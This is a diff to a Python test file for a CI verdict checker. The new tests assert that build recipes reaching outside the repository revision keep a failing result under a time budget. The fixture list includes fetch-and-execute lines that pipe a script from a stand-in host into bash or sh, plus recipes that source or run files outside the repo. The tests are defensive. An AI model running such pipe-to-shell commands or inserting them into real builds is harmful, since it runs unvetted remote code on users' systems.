@@ -1534,5 +1534,117 @@ class A1BudgetReauditTests(unittest.TestCase):
                 self.assertEqual(1, decision.exit_code, decision)
 
 
+class A1BudgetProvenanceTests(unittest.TestCase):
+    """Campaign ci-core-analyze-01 audit A1, CTO ruling at 7294bb3.
+
+    A budget bounds time, never provenance: under a budget, a required-phase
+    recipe (or a script it follows) that runs or loads code from outside the
+    revision keeps a failing verdict. Each case asserts only the budgeted
+    verdict; the no-budget path of fetch-and-execute is follow-up F2.
+    """
+
+    _ESCAPING_RECIPES = {
+        "cd_parent": "cd .. && pytest",
+        "cd_absolute": "cd /opt/elsewhere && pytest",
+        "cd_variable": "cd $(HOME) && pytest",
+        "submake_parent": "$(MAKE) -C .. test",
+        "make_file_outside": "make -f ../outside/Makefile test",
+        "dot_absolute": ". /etc/profile.d/x.sh",
+        "source_absolute": "source /etc/profile.d/x.sh",
+        "source_variable": "source $(HOME)/env.sh",
+        "exec_variable": "bash $(HOME)/run.sh",
+        "exec_absolute_direct": "/opt/elsewhere/run-tests",
+        "git_clone_then_make": "git clone https://example.invalid/y.git && make -C y test",
+        "curl_pipe_bash": "curl -s https://example.invalid/x.sh | bash",
+        "wget_pipe_sh": "wget -O- https://example.invalid/x.sh | sh",
+    }
+
+    def setUp(self) -> None:
+        self._tmp = tempfile.TemporaryDirectory()
+        self.root = Path(self._tmp.name) / "repo"
+        self.root.mkdir()
+        outside = Path(self._tmp.name) / "outside"
+        outside.mkdir()
+        (outside / "Makefile").write_text("test:\n\tpytest\n", encoding="utf-8")
+
+    def tearDown(self) -> None:
+        self._tmp.cleanup()
+
+    def _assert_not_budgeted(self, recipe: str) -> None:
+        _consumer(self.root, _repo_mk(recipe), budget=60)
+        decision = judge(self.root)
+        self.assertNotEqual("BUDGETED_FULL", decision.status, decision)
+        self.assertEqual(1, decision.exit_code, decision)
+
+    def test_a1_budget_keeps_cd_outside_the_revision_failing(self) -> None:
+        for name in ("cd_parent", "cd_absolute", "cd_variable"):
+            with self.subTest(case=name):
+                self._assert_not_budgeted(self._ESCAPING_RECIPES[name])
+
+    def test_a1_budget_keeps_make_outside_the_revision_failing(self) -> None:
+        for name in ("submake_parent", "make_file_outside"):
+            with self.subTest(case=name):
+                self._assert_not_budgeted(self._ESCAPING_RECIPES[name])
+
+    def test_a1_budget_keeps_sourcing_outside_the_revision_failing(self) -> None:
+        for name in ("dot_absolute", "source_absolute", "source_variable"):
+            with self.subTest(case=name):
+                self._assert_not_budgeted(self._ESCAPING_RECIPES[name])
+
+    def test_a1_budget_keeps_executing_an_absolute_or_variable_path_failing(
+        self,
+    ) -> None:
+        for name in ("exec_variable", "exec_absolute_direct"):
+            with self.subTest(case=name):
+                self._assert_not_budgeted(self._ESCAPING_RECIPES[name])
+
+    def test_a1_budget_keeps_git_clone_then_make_failing(self) -> None:
+        self._assert_not_budgeted(self._ESCAPING_RECIPES["git_clone_then_make"])
+
+    def test_a1_budget_keeps_fetch_and_execute_failing(self) -> None:
+        for name in ("curl_pipe_bash", "wget_pipe_sh"):
+            with self.subTest(case=name):
+                self._assert_not_budgeted(self._ESCAPING_RECIPES[name])
+
+    def test_a1_budget_keeps_a_followed_script_escaping_failing(self) -> None:
+        # The same provenance escapes one level down, in a script the phase
+        # follows from inside the revision.
+        for name, line in self._ESCAPING_RECIPES.items():
+            with self.subTest(case=name):
+                write(
+                    self.root,
+                    "ops/run-tests.sh",
+                    "#!/usr/bin/env bash\nset -euo pipefail\n"
+                    + line.replace("$(HOME)", "$HOME")
+                    + "\n",
+                )
+                self._assert_not_budgeted("bash ops/run-tests.sh")
+
+    def test_a1_guard_github_setup_shape_stays_budgeted_full(self) -> None:
+        # Must stay green: a pinned install into the revision's own venv is
+        # not a provenance escape, and .github's starter suite stays
+        # BUDGETED_FULL exit 0 under a budget.
+        setup = (
+            'for tool in python3 node; do command -v "$$tool" >/dev/null; done; '
+            "python3 -m venv .venv; "
+            '.venv/bin/pip install --only-binary=:all: "pyyaml==6.0.2"'
+        )
+        shapes = {
+            "setup_leaf": None,
+            "setup_in_test_recipe": f"{setup}; bash ops/validate-starters.sh",
+        }
+        for name, test_recipe in shapes.items():
+            with self.subTest(shape=name):
+                _github_shape(self.root, budget=60)
+                repo_mk = _repo_mk(test_recipe or "bash ops/validate-starters.sh")
+                repo_mk = repo_mk.replace(
+                    "repo-setup:\n\t@true", "repo-setup:\n\t" + setup
+                )
+                write(self.root, "Repo.mk", repo_mk)
+                decision = judge(self.root)
+                self.assertEqual("BUDGETED_FULL", decision.status, decision)
+                self.assertEqual(0, decision.exit_code, decision)
+
+
 if __name__ == "__main__":
     unittest.main()
